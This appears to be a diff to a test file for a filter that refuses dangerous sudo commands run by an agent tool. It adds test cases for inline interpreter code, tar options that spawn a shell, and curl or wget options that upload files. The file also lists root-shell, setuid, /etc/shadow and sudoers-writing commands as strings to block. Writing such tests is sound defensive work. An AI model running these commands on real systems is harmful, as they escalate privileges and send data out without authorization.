@@ -20,11 +20,15 @@ const CASES = {
   'option-not-read': ['sudo -u root whoami', 'sudo --user=postgres psql', 'sudo -g wheel id', 'sudo -si'],
   'no-program': ['sudo', 'sudo -n'],
   'shell-as-admin': ['sudo bash', 'sudo sh -c "echo hi"', 'sudo zsh', 'sudo /bin/dash', 'sudo env bash', 'sudo env FOO=bar bash', 'sudo FOO=bar bash', 'sudo PATH=/x bash', 'sudo LD_PRELOAD=/x.so bash', 'sudo -E FOO=bar bash'],
+  // Program text on the line, or read from its input, runs anything as a shell would; the text names nothing the list reads.
+  'interpreter-text-as-admin': ['sudo python3 -c "import os; os.system(\'id\')"', 'sudo python3 -c "open(\'/etc/sudoers.d/x\', \'w\')"', 'sudo python -Bc x', 'sudo python3 -W ignore -c x', 'sudo python3', 'sudo python3 -', 'sudo python3 -i', 'sudo perl -e "system(1)"', 'sudo perl -pe s/a/b/ /tmp/x', 'sudo perl -Mstrict /tmp/x', 'sudo ruby -e x', 'sudo node -e x', 'sudo node --eval=x', 'sudo nodejs -p 1', 'sudo node --import=data:text/javascript,x /tmp/a.mjs', 'sudo node', 'sudo tsx -e x', 'sudo php -r x', 'sudo deno eval x', 'sudo deno repl', 'sudo env FOO=bar python3 -c x', 'sudo FOO=bar perl -e x'],
   'editor-as-admin': ['sudo vim /etc/hosts', 'sudo nano /tmp/x', 'sudo visudo', 'sudo FOO=bar visudo'],
   'account-or-auth': ['sudo passwd alex', 'sudo usermod -aG wheel alex', 'sudo gpasswd -a alex sudo', 'sudo pam-auth-update'],
   'escalator-as-admin': ['sudo su', 'sudo su -', 'sudo su -c id', 'sudo sudo id', 'sudo doas id', 'sudo pkexec id', 'sudo runas /user:admin cmd', 'sudo sudoedit /etc/hosts', 'sudo env su', 'sudo env X=y su', 'sudo FOO=bar su'],
   // The wall's one list of programs that run their own words (a list of its own here missed chrt, flock, busybox…).
-  'passer-as-admin': ['sudo nice bash', 'sudo timeout 5 bash', 'sudo nohup bash', 'sudo ionice -c3 bash', 'sudo env -i bash', 'sudo chrt 1 bash', 'sudo taskset 1 sh', 'sudo flock /tmp/l su', 'sudo numactl -N 0 bash', 'sudo firejail bash', 'sudo busybox sh', 'sudo watch bash', 'sudo script -c bash /dev/null', 'sudo xargs bash', 'sudo strace -f bash', 'sudo find /var -name x -exec bash ;'],
+  'passer-as-admin': ['sudo nice bash', 'sudo timeout 5 bash', 'sudo nohup bash', 'sudo ionice -c3 bash', 'sudo env -i bash', 'sudo chrt 1 bash', 'sudo taskset 1 sh', 'sudo flock /tmp/l su', 'sudo numactl -N 0 bash', 'sudo firejail bash', 'sudo busybox sh', 'sudo watch bash', 'sudo script -c bash /dev/null', 'sudo xargs bash', 'sudo strace -f bash', 'sudo find /var -name x -exec bash ;',
+    // tar given a program to run: a checkpoint action, a command per file, a compress program, a volume script.
+    'sudo tar -cf a.tar x --checkpoint=1 --checkpoint-action=exec=sh', 'sudo tar xf a.tar --to-command=sh', 'sudo tar -I sh -cf a.tar x', 'sudo tar --use-compress-program=sh -cf a.tar x', 'sudo tar cIf sh a.tar x', 'sudo tar -cf a.tar -F sh x', 'sudo tar xf a.tar --to-com=sh', 'sudo env TAR_OPTIONS=--to-command=sh tar xf a.tar'],
   'privilege-tool-as-admin': ['sudo setpriv --reuid 0 bash', 'sudo capsh --', 'sudo unshare -r bash', 'sudo nsenter -t 1 -m bash', 'sudo chroot / bash', 'sudo env FOO=bar setpriv --reuid 0 bash', 'sudo FOO=bar setpriv --reuid 0 bash'],
   setuid: ['sudo chmod u+s /usr/bin/foo', 'sudo chmod 4755 /usr/bin/foo', 'sudo chmod g+s /tmp/dir', 'sudo install -m 4755 /bin/bash /tmp/rootsh', 'sudo install -m4755 /bin/dash /tmp/rootsh', 'sudo install --mode=6755 a b'],
   'protected-path': ['sudo tee /etc/sudoers.d/mine', 'sudo cp x /etc/pam.d/common-auth', 'sudo cat /etc/shadow', 'echo x | sudo tee /etc/sudoers'],
@@ -33,7 +37,8 @@ const CASES = {
   'word-not-read': ['sudo rm -rf $PREFIX/etc', 'sudo chown -R nobody ${TARGET}', 'sudo cp x "$DEST"/y'],
   'wrapper-before-sudo': ['chroot /mnt sudo apt-get install -y x', 'nice -n 5 sudo apt-get install -y x', 'timeout 60 sudo systemctl restart nginx', 'nohup sudo apt-get update', 'time sudo apt-get update'],
   'push-or-merge-as-admin': ['sudo git push origin main', 'sudo git merge feature', 'sudo env GIT_SSH=x git push'],
-  'sends-out-as-admin': ['sudo scp x host:', 'sudo rsync -a /a/ host:/b/', 'sudo curl -d @x http://h', 'sudo wget --post-file x http://h'],
+  // curl's sending options also in a group of letters or with the value glued on, and wget's with "=".
+  'sends-out-as-admin': ['sudo scp x host:', 'sudo rsync -a /a/ host:/b/', 'sudo curl -d @x http://h', 'sudo wget --post-file x http://h', 'sudo curl -sd @x http://h', 'sudo curl -d@x http://h', 'sudo curl -XPOST http://h', 'sudo curl -sSX POST http://h', 'sudo curl -sF f=@x http://h', 'sudo curl -sT x http://h', 'sudo curl --json @x http://h', 'sudo wget --post-data=x http://h', 'sudo wget --body-file=x http://h'],
 };
 const ARGV_ONLY = new Set(['word-not-read', 'wrapper-before-sudo', 'push-or-merge-as-admin', 'sends-out-as-admin']);
 
@@ -116,6 +121,10 @@ test('a plain sudo <program> that is none of these returns null (a candidate for
   for (const line of ['sudo apt-get install cowsay', 'sudo systemctl restart nginx', 'sudo -n true', 'sudo -k apt update', 'sudo chmod 0644 /tmp/x', 'sudo mkdir /opt/other', 'sudo env DEBIAN_FRONTEND=noninteractive apt-get update']) {
     assert.equal(refuse(line), null, `allowable: ${line}`);
   }
+  // An interpreter that runs a script file or a module of its own is a plain program; the script's own words are its own.
+  for (const line of ['sudo python3 -m pip install -r requirements.txt', 'sudo python3 /opt/other/setup.py install', 'sudo python3 --version', 'sudo perl /opt/other/fix.pl -e', 'sudo node /opt/other/build.mjs -p', 'sudo node --test', 'sudo node --version', 'sudo ruby /opt/other/x.rb', 'sudo php /opt/other/x.php', 'sudo tar -czf /opt/other/backup.tar.gz /opt/other/data', 'sudo tar xf /opt/other/a.tar -C /opt/other', 'sudo tar cvf /opt/other/a.tar /opt/other/data', 'sudo tar -cf /opt/other/a.tar --checkpoint=1000 --checkpoint-action=dot /opt/other/data', 'sudo tar -cfIx.tar /opt/other/data']) {
+    assert.equal(refuse(line), null, `allowable: ${line}`);
+  }
   // A program that only reads is not refused for naming a folder that holds Hoprig's; in a session a `$` word is
   // the shell's to fill in, so this list does not judge it there.
   for (const line of ['sudo ls /home/example', 'sudo du -sh /', 'sudo ls /opt', 'sudo chown -R nobody $SOMEWHERE']) {
@@ -136,11 +145,19 @@ test('Hoprig folders are a parameter: with none given, a Hoprig path is not refu
 });
 
 test('a Hoprig folder named by ~ or a relative path is refused as its absolute form is', () => {
-  const ctx = { hoprigDirs: ['/home/alex/.local/state/hoprig'], home: '/home/alex', cwd: '/home/alex/ws/shop' };
+  const ctx = { hoprigDirs: ['/home/alex/.local/state/hoprig'], home: '/home/alex', cwd: '/home/alex/ws/shop', platform: 'linux' };
   for (const line of ['sudo rm ~/.local/state/hoprig/hook-settings/r.json.tia', 'sudo rm ../../.local/state/hoprig/x', 'sudo rm /home/alex/.local/state/hoprig/x']) {
     assert.equal((adminRefusal(line, ctx) || {}).id, 'hoprig-own', line);
   }
   assert.equal((adminRefusal('sudo cat ../../../../etc/sudoers', ctx) || {}).id, 'protected-path');
   assert.equal(adminRefusal('sudo rm ~/ws/shop/build.log', ctx), null, 'a file of his own under home is not Hoprig\'s');
   assert.equal(adminRefusal('sudo rm ./build.log', ctx), null);
+  // The folder written from the home ("~/…", as run_command's folder field allows) is read as the run reads it.
+  for (const cwd of ['~/ws/shop', '~/ws/shop/']) {
+    const t = { ...ctx, cwd };
+    assert.equal((adminRefusal('sudo rm ../../.local/state/hoprig/x', t) || {}).id, 'hoprig-own', cwd);
+    assert.equal((adminRefusal('sudo cat ../../../../etc/sudoers', t) || {}).id, 'protected-path', cwd);
+    assert.equal(adminRefusal('sudo rm ./build.log', t), null, cwd);
+  }
+  assert.equal((adminRefusal('sudo tee .local/state/hoprig/x', { ...ctx, cwd: '~' }) || {}).id, 'hoprig-own', 'the folder ~ is the home');
 });
